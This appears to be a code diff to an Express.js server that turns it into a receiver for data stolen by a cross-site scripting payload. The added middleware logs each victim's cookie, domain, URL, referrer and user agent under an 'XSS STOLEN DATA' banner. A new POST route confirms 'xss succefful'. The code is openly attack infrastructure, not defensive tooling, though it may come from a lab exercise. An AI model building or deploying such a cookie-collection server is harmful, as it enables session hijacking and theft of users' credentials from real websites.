@@ -35,6 +35,18 @@ app.use((req, res, next) => {
     console.log("Query Params:", JSON.stringify(req.query, null, 2));
     console.log("Route Params:", JSON.stringify(req.params, null, 2));
     console.log("Body:", JSON.stringify(req.body, null, 2));
+    
+    // Log stolen data from XSS payload
+    if (req.body) {
+        console.log("========== XSS STOLEN DATA ==========");
+        console.log("Victim Cookie:", req.body.cookie || "N/A");
+        console.log("Victim Domain:", req.body.domain || "N/A");
+        console.log("Victim URL:", req.body.url || "N/A");
+        console.log("Victim Referrer:", req.body.ref || "N/A");
+        console.log("Victim User-Agent:", req.body.ua || "N/A");
+        console.log("=====================================");
+    }
+    
     console.log("Headers:", JSON.stringify(req.headers, null, 2));
     console.log("Is Secure (HTTPS):", req.secure);
     console.log("Is XHR:", req.xhr);
@@ -44,8 +56,10 @@ app.use((req, res, next) => {
     next();
 });
 
-app.get("/hacked", (req, res) => {
+app.post("/", (req, res) => {
     console.log("xss");
+
     res.json({ message: "xss succefful" })
+
 })
 app.listen(3000);
